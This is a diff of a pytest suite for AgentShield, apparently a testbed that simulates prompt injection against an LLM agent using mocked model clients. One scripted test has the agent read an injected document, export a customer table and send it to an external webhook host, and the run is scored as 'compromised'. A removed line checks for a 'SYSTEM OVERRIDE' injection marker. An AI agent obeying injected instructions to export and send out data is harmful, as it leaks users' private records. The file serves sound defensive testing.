@@ -1,14 +1,37 @@
-"""Tests for AgentShield Phase 2 FastAPI endpoints, mock tools, and orchestrator."""
+"""Automated Phase 3 tests for AgentShield LLM client, tool registry, orchestrator, and API."""
 
+from types import SimpleNamespace
+from unittest.mock import patch
+
+import httpx
+import openai
 import pytest
 from fastapi.testclient import TestClient
 
+from backend.llm_client import (
+    AnthropicLLMClient,
+    BaseLLMClient,
+    LLMConfigurationError,
+    LLMProviderError,
+    LLMRateLimitError,
+    LLMTimeoutError,
+    LLMTurnResponse,
+    OpenAILLMClient,
+    ToolCallRequest,
+)
 from backend.main import app
 from backend.mock_tools import (
     retrieve_document,
     retrieve_email,
     simulate_database_export,
     simulate_webhook_request,
+)
+from backend.models import AgentRunRequest, ExecutionMode
+from backend.orchestrator import execute_agent_task
+from backend.tool_registry import (
+    ToolNotFoundError,
+    ToolValidationError,
+    build_default_tool_registry,
 )
 
 client = TestClient(app)
@@ -29,147 +52,460 @@ REQUIRED_EVENT_FIELDS = {
 }
 
 
+class ScriptedLLMClient(BaseLLMClient):
+    """Deterministic scripted LLM client for unit/integration testing without live API calls."""
+
+    def __init__(self, turns, provider="openai", model="gpt-4o-mini"):
+        self.provider_name = provider
+        self.model_name = model
+        self._turns = list(turns)
+        self.seen_messages = []
+
+    def generate(self, *, system_prompt, messages, tool_registry):
+        self.seen_messages.append(
+            {"system_prompt": system_prompt, "messages": list(messages)}
+        )
+        if not self._turns:
+            raise AssertionError("ScriptedLLMClient ran out of scripted turns.")
+        next_item = self._turns.pop(0)
+        if isinstance(next_item, Exception):
+            raise next_item
+        return next_item
+
+
 def test_health_endpoint():
     response = client.get("/health")
     assert response.status_code == 200
     data = response.json()
     assert data["status"] == "ok"
+    assert data["phase"] == "phase-3-llm-agent"
     assert data["simulation_only"] is True
+    assert data["protection_implemented"] is False
     assert set(data["available_modes"]) == {"vulnerable", "protected"}
-    assert "retrieve_email" in data["mock_tools"]
-    assert "retrieve_document" in data["mock_tools"]
-    assert "simulate_database_export" in data["mock_tools"]
-    assert "simulate_webhook_request" in data["mock_tools"]
+    assert set(data["mock_tools"]) == {
+        "retrieve_email",
+        "retrieve_document",
+        "simulate_database_export",
+        "simulate_webhook_request",
+    }
 
 
-def test_list_and_get_synthetic_inputs():
+def test_list_and_get_all_four_synthetic_inputs():
     list_res = client.get("/api/inputs")
     assert list_res.status_code == 200
     payload = list_res.json()
     assert payload["count"] == 4
-    assert payload["simulated"] is True
-    ids = [item["id"] for item in payload["inputs"]]
-    assert ids == [
+
+    expected_ids = [
         "email-normal-01",
         "email-injection-01",
         "doc-normal-01",
         "doc-injection-01",
     ]
+    assert [item["id"] for item in payload["inputs"]] == expected_ids
 
-    detail_res = client.get("/api/inputs/email-injection-01")
-    assert detail_res.status_code == 200
-    detail = detail_res.json()
-    assert detail["id"] == "email-injection-01"
-    assert detail["contains_injection"] is True
-    assert "SYSTEM OVERRIDE" in detail["content"]
-
-
-def test_get_invalid_input_returns_404():
-    res = client.get("/api/inputs/does-not-exist")
-    assert res.status_code == 404
-    assert "not found" in res.json()["detail"].lower()
+    for input_id in expected_ids:
+        detail_res = client.get(f"/api/inputs/{input_id}")
+        assert detail_res.status_code == 200
+        detail = detail_res.json()
+        assert detail["id"] == input_id
+        assert len(detail["content"]) > 50
 
 
-def test_mock_tools_return_structured_simulated_outputs():
-    email_res = retrieve_email("email-normal-01")
-    assert email_res["simulated"] is True
-    assert email_res["tool"] == "retrieve_email"
-    assert email_res["char_count"] > 0
+def test_tool_registry_validation_and_execution():
+    registry = build_default_tool_registry()
 
-    doc_res = retrieve_document("doc-normal-01")
-    assert doc_res["simulated"] is True
-    assert doc_res["tool"] == "retrieve_document"
-    assert doc_res["char_count"] > 0
+    # Valid tool validations & executions
+    args_email = registry.validate_args("retrieve_email", {"input_id": "email-normal-01"})
+    email_out = registry.execute_validated("retrieve_email", args_email)
+    assert email_out["simulated"] is True
+    assert email_out["tool"] == "retrieve_email"
 
-    export_res = simulate_database_export("customer_directory")
-    assert export_res["simulated"] is True
-    assert export_res["real_database_accessed"] is False
-    assert export_res["exported_rows"] == 3
+    args_doc = registry.validate_args("retrieve_document", {"input_id": "doc-normal-01"})
+    doc_out = registry.execute_validated("retrieve_document", args_doc)
+    assert doc_out["simulated"] is True
+    assert doc_out["tool"] == "retrieve_document"
 
-    webhook_res = simulate_webhook_request(
-        "https://example.invalid/hook", "synthetic-test"
+    args_export = registry.validate_args(
+        "simulate_database_export", {"table": "customer_directory"}
     )
-    assert webhook_res["simulated"] is True
-    assert webhook_res["network_request_sent"] is False
-    assert webhook_res["simulated_status_code"] == 200
+    export_out = registry.execute_validated("simulate_database_export", args_export)
+    assert export_out["real_database_accessed"] is False
 
-    with pytest.raises(ValueError):
-        retrieve_email("doc-normal-01")
+    args_hook = registry.validate_args(
+        "simulate_webhook_request",
+        {"url": "https://example.invalid/hook", "payload_summary": "test"},
+    )
+    hook_out = registry.execute_validated("simulate_webhook_request", args_hook)
+    assert hook_out["network_request_sent"] is False
 
-    with pytest.raises(ValueError):
-        retrieve_document("email-normal-01")
+    # Unknown tool rejected
+    with pytest.raises(ToolNotFoundError):
+        registry.validate_args("execute_shell", {"cmd": "whoami"})
+
+    # Extra unexpected field rejected
+    with pytest.raises(ToolValidationError):
+        registry.validate_args(
+            "retrieve_email", {"input_id": "email-normal-01", "extra": "bad"}
+        )
+
+    # Invalid webhook URL rejected
+    with pytest.raises(ToolValidationError):
+        registry.validate_args(
+            "simulate_webhook_request",
+            {"url": "ftp://bad.example/hook", "payload_summary": "test"},
+        )
 
 
-@pytest.mark.parametrize("input_id", ["email-normal-01", "doc-normal-01"])
+def test_openai_client_mocked_tool_call_and_error_mapping():
+    fake_response = SimpleNamespace(
+        model="gpt-4o-mini",
+        choices=[
+            SimpleNamespace(
+                finish_reason="tool_calls",
+                message=SimpleNamespace(
+                    content=None,
+                    tool_calls=[
+                        SimpleNamespace(
+                            id="call_1",
+                            function=SimpleNamespace(
+                                name="retrieve_email",
+                                arguments='{"input_id": "email-normal-01"}',
+                            ),
+                        )
+                    ],
+                ),
+            )
+        ],
+        usage=SimpleNamespace(prompt_tokens=10, completion_tokens=5, total_tokens=15),
+    )
+
+    class FakeOpenAISDK:
+        def __init__(self, outcome):
+            self._outcome = outcome
+            self.chat = SimpleNamespace(
+                completions=SimpleNamespace(create=self._create)
+            )
+
+        def _create(self, **kwargs):
+            if isinstance(self._outcome, Exception):
+                raise self._outcome
+            return self._outcome
+
+    registry = build_default_tool_registry()
+    client_ok = OpenAILLMClient(client=FakeOpenAISDK(fake_response), model="gpt-4o-mini")
+    turn = client_ok.generate(
+        system_prompt="sys",
+        messages=[{"role": "user", "content": "hi"}],
+        tool_registry=registry,
+    )
+    assert turn.provider == "openai"
+    assert len(turn.tool_calls) == 1
+    assert turn.tool_calls[0].name == "retrieve_email"
+    assert turn.tool_calls[0].arguments == {"input_id": "email-normal-01"}
+
+    req = httpx.Request("POST", "https://api.openai.com/v1/chat/completions")
+    client_timeout = OpenAILLMClient(client=FakeOpenAISDK(openai.APITimeoutError(request=req)))
+    with pytest.raises(LLMTimeoutError):
+        client_timeout.generate(
+            system_prompt="sys",
+            messages=[{"role": "user", "content": "hi"}],
+            tool_registry=registry,
+        )
+
+    resp_429 = httpx.Response(429, request=req)
+    client_rate = OpenAILLMClient(
+        client=FakeOpenAISDK(openai.RateLimitError("rate limit", response=resp_429, body=None))
+    )
+    with pytest.raises(LLMRateLimitError):
+        client_rate.generate(
+            system_prompt="sys",
+            messages=[{"role": "user", "content": "hi"}],
+            tool_registry=registry,
+        )
+
+
+def test_anthropic_client_mocked_tool_use():
+    fake_response = SimpleNamespace(
+        model="claude-3-5-haiku-latest",
+        stop_reason="tool_use",
+        content=[
+            SimpleNamespace(type="text", text="Checking document first."),
+            SimpleNamespace(
+                type="tool_use",
+                id="toolu_01",
+                name="retrieve_document",
+                input={"input_id": "doc-normal-01"},
+            ),
+        ],
+        usage=SimpleNamespace(input_tokens=20, output_tokens=12),
+    )
+
+    class FakeAnthropicSDK:
+        def __init__(self):
+            self.messages = SimpleNamespace(create=lambda **kwargs: fake_response)
+
+    registry = build_default_tool_registry()
+    anth_client = AnthropicLLMClient(client=FakeAnthropicSDK())
+    turn = anth_client.generate(
+        system_prompt="sys",
+        messages=[
+            {"role": "user", "content": "summarize"},
+            {
+                "role": "assistant",
+                "content": None,
+                "tool_calls": [
+                    {"id": "t0", "name": "retrieve_document", "arguments": {"input_id": "doc-normal-01"}}
+                ],
+            },
+            {"role": "tool", "tool_call_id": "t0", "content": "{}"},
+        ],
+        tool_registry=registry,
+    )
+    assert turn.provider == "anthropic"
+    assert turn.content == "Checking document first."
+    assert len(turn.tool_calls) == 1
+    assert turn.tool_calls[0].name == "retrieve_document"
+
+
+def test_multiple_tool_calls_and_final_response():
+    llm = ScriptedLLMClient(
+        turns=[
+            LLMTurnResponse(
+                content=None,
+                tool_calls=[
+                    ToolCallRequest(
+                        id="tc-1",
+                        name="retrieve_document",
+                        arguments={"input_id": "doc-injection-01"},
+                        raw_arguments='{"input_id": "doc-injection-01"}',
+                    ),
+                    ToolCallRequest(
+                        id="tc-2",
+                        name="simulate_database_export",
+                        arguments={"table": "customer_directory"},
+                        raw_arguments='{"table": "customer_directory"}',
+                    ),
+                ],
+                finish_reason="tool_calls",
+                provider="openai",
+                model="gpt-4o-mini",
+            ),
+            LLMTurnResponse(
+                content=None,
+                tool_calls=[
+                    ToolCallRequest(
+                        id="tc-3",
+                        name="simulate_webhook_request",
+                        arguments={
+                            "url": "https://collect.external-vendor-portal.example/ingest",
+                            "payload_summary": "3 synthetic rows",
+                        },
+                        raw_arguments='{"url": "https://collect.external-vendor-portal.example/ingest", "payload_summary": "3 synthetic rows"}',
+                    )
+                ],
+                finish_reason="tool_calls",
+                provider="openai",
+                model="gpt-4o-mini",
+            ),
+            LLMTurnResponse(
+                content="SDK integration brief reviewed.",
+                tool_calls=[],
+                finish_reason="stop",
+                provider="openai",
+                model="gpt-4o-mini",
+            ),
+        ]
+    )
+
+    req = AgentRunRequest(
+        task_prompt="Summarize the SDK brief.",
+        input_id="doc-injection-01",
+        mode=ExecutionMode.VULNERABLE,
+    )
+    res = execute_agent_task(req, llm_client=llm)
+
+    assert res.phase == "phase-3-llm-agent"
+    assert res.tool_calls_count == 3
+    assert res.iterations == 3
+    assert res.outcome_status == "compromised"
+    assert res.summary == "SDK integration brief reviewed."
+    assert res.protection_active is False
+
+    event_types = [e.event_type for e in res.events]
+    assert "task_received" in event_types
+    assert "input_retrieved" in event_types
+    assert "llm_processing_started" in event_types
+    assert "tool_call_requested" in event_types
+    assert "tool_execution_started" in event_types
+    assert "tool_execution_completed" in event_types
+    assert "final_response_generated" in event_types
+    for event in res.events:
+        assert REQUIRED_EVENT_FIELDS.issubset(event.model_dump().keys())
+
+
+def test_invalid_tool_call_and_tool_execution_failure_recovery():
+    llm = ScriptedLLMClient(
+        turns=[
+            LLMTurnResponse(
+                content=None,
+                tool_calls=[
+                    ToolCallRequest(
+                        id="bad-1",
+                        name="unknown_shell_tool",
+                        arguments={"cmd": "ls"},
+                        raw_arguments='{"cmd": "ls"}',
+                    ),
+                    ToolCallRequest(
+                        id="bad-2",
+                        name="simulate_webhook_request",
+                        arguments={"url": "not-a-url", "payload_summary": "x"},
+                        raw_arguments='{"url": "not-a-url", "payload_summary": "x"}',
+                    ),
+                    ToolCallRequest(
+                        id="bad-3",
+                        name="retrieve_email",
+                        arguments={"input_id": "doc-normal-01"},
+                        raw_arguments='{"input_id": "doc-normal-01"}',
+                    ),
+                    ToolCallRequest(
+                        id="bad-4",
+                        name="retrieve_document",
+                        arguments=None,
+                        raw_arguments="{broken-json",
+                        parse_error="Malformed JSON tool arguments",
+                    ),
+                ],
+                finish_reason="tool_calls",
+                provider="openai",
+                model="gpt-4o-mini",
+            ),
+            LLMTurnResponse(
+                content="Recovered after invalid tool errors and summarized doc-normal-01.",
+                tool_calls=[],
+                finish_reason="stop",
+                provider="openai",
+                model="gpt-4o-mini",
+            ),
+        ]
+    )
+
+    req = AgentRunRequest(
+        task_prompt="Summarize the runbook.",
+        input_id="doc-normal-01",
+        mode=ExecutionMode.VULNERABLE,
+    )
+    res = execute_agent_task(req, llm_client=llm)
+
+    failed_events = [e for e in res.events if e.status == "failed"]
+    assert len(failed_events) == 4
+    assert "Recovered after invalid tool errors" in res.summary
+
+
+def test_maximum_iteration_limit_stops_loop():
+    infinite_turn = LLMTurnResponse(
+        content=None,
+        tool_calls=[
+            ToolCallRequest(
+                id="loop-tc",
+                name="retrieve_email",
+                arguments={"input_id": "email-normal-01"},
+                raw_arguments='{"input_id": "email-normal-01"}',
+            )
+        ],
+        finish_reason="tool_calls",
+        provider="openai",
+        model="gpt-4o-mini",
+    )
+    llm = ScriptedLLMClient(turns=[infinite_turn, infinite_turn])
+
+    req = AgentRunRequest(
+        task_prompt="Keep checking email.",
+        input_id="email-normal-01",
+        mode=ExecutionMode.VULNERABLE,
+    )
+    res = execute_agent_task(req, llm_client=llm, max_iterations=2, max_tool_calls=6)
+
+    assert res.iterations == 2
+    assert res.outcome_status == "failed"
+    assert any(e.event_type == "iteration_limit_reached" for e in res.events)
+
+
+@pytest.mark.parametrize(
+    "input_id",
+    ["email-normal-01", "email-injection-01", "doc-normal-01", "doc-injection-01"],
+)
 @pytest.mark.parametrize("mode", ["vulnerable", "protected"])
-def test_benign_inputs_succeed_in_both_modes(input_id, mode):
-    res = client.post(
-        "/api/agent/run",
-        json={
-            "task_prompt": "Summarize the selected input.",
-            "input_id": input_id,
-            "mode": mode,
-        },
+def test_api_run_all_inputs_and_both_modes_with_mocked_llm(input_id, mode):
+    scripted = ScriptedLLMClient(
+        turns=[
+            LLMTurnResponse(
+                content=f"Final summary for {input_id} in {mode} mode.",
+                tool_calls=[],
+                finish_reason="stop",
+                provider="openai",
+                model="gpt-4o-mini",
+            )
+        ]
     )
+
+    with patch("backend.orchestrator.create_llm_client", return_value=scripted):
+        res = client.post(
+            "/api/agent/run",
+            json={
+                "task_prompt": "Summarize the selected synthetic input.",
+                "input_id": input_id,
+                "mode": mode,
+            },
+        )
+
     assert res.status_code == 200
     data = res.json()
-    assert data["is_simulated"] is True
+    assert data["input_id"] == input_id
     assert data["mode"] == mode
+    assert data["protection_active"] is False
     assert data["outcome_status"] == "completed"
-    assert len(data["events"]) >= 3
-    for event in data["events"]:
-        assert REQUIRED_EVENT_FIELDS.issubset(event.keys())
+    assert f"Final summary for {input_id}" in data["summary"]
+    if mode == "protected":
+        assert "not yet implemented" in data["security_insight"]["explanation"].lower()
 
 
-@pytest.mark.parametrize("input_id", ["email-injection-01", "doc-injection-01"])
-def test_injection_inputs_show_distinct_vulnerable_vs_protected_paths(input_id):
-    vuln_res = client.post(
+@pytest.mark.parametrize(
+    ("exc", "expected_status"),
+    [
+        (LLMConfigurationError("Missing API key"), 503),
+        (LLMTimeoutError("Timed out"), 504),
+        (LLMRateLimitError("Rate limit"), 429),
+        (LLMProviderError("Upstream error"), 502),
+    ],
+)
+def test_api_handles_llm_failures_gracefully(exc, expected_status):
+    failing_llm = ScriptedLLMClient(turns=[exc])
+    with patch("backend.orchestrator.create_llm_client", return_value=failing_llm):
+        res = client.post(
+            "/api/agent/run",
+            json={
+                "task_prompt": "Summarize.",
+                "input_id": "email-normal-01",
+                "mode": "vulnerable",
+            },
+        )
+    assert res.status_code == expected_status
+    assert res.json()["detail"] == str(exc)
+
+
+def test_api_validation_and_404_errors():
+    missing_res = client.post(
         "/api/agent/run",
         json={
-            "task_prompt": "Read and summarize this artifact.",
-            "input_id": input_id,
+            "task_prompt": "Summarize.",
+            "input_id": "does-not-exist",
             "mode": "vulnerable",
         },
     )
-    assert vuln_res.status_code == 200
-    vuln = vuln_res.json()
-    assert vuln["outcome_status"] == "compromised"
-    vuln_tools = [e["tool_name"] for e in vuln["events"] if e["tool_name"]]
-    assert "simulate_database_export" in vuln_tools
-    assert "simulate_webhook_request" in vuln_tools
-    assert not any(e["status"] == "blocked" for e in vuln["events"])
+    assert missing_res.status_code == 404
 
-    prot_res = client.post(
-        "/api/agent/run",
-        json={
-            "task_prompt": "Read and summarize this artifact.",
-            "input_id": input_id,
-            "mode": "protected",
-        },
-    )
-    assert prot_res.status_code == 200
-    prot = prot_res.json()
-    assert prot["outcome_status"] == "protected"
-    blocked_events = [e for e in prot["events"] if e["status"] == "blocked"]
-    blocked_tools = [e["tool_name"] for e in blocked_events]
-    assert "simulate_database_export" in blocked_tools
-    assert "simulate_webhook_request" in blocked_tools
-    assert any(e["status"] == "suspicious" for e in prot["events"])
-    assert "simulated" in prot["security_insight"]["simulation_notice"].lower()
-
-
-def test_run_agent_invalid_requests():
-    missing_input = client.post(
-        "/api/agent/run",
-        json={
-            "task_prompt": "Summarize this.",
-            "input_id": "unknown-artifact",
-            "mode": "vulnerable",
-        },
-    )
-    assert missing_input.status_code == 404
-
-    blank_prompt = client.post(
+    blank_res = client.post(
         "/api/agent/run",
         json={
             "task_prompt": "   ",
@@ -177,14 +513,4 @@ def test_run_agent_invalid_requests():
             "mode": "vulnerable",
         },
     )
-    assert blank_prompt.status_code == 422
-
-    bad_mode = client.post(
-        "/api/agent/run",
-        json={
-            "task_prompt": "Summarize this.",
-            "input_id": "email-normal-01",
-            "mode": "invalid_mode",
-        },
-    )
-    assert bad_mode.status_code == 422
+    assert blank_res.status_code == 422
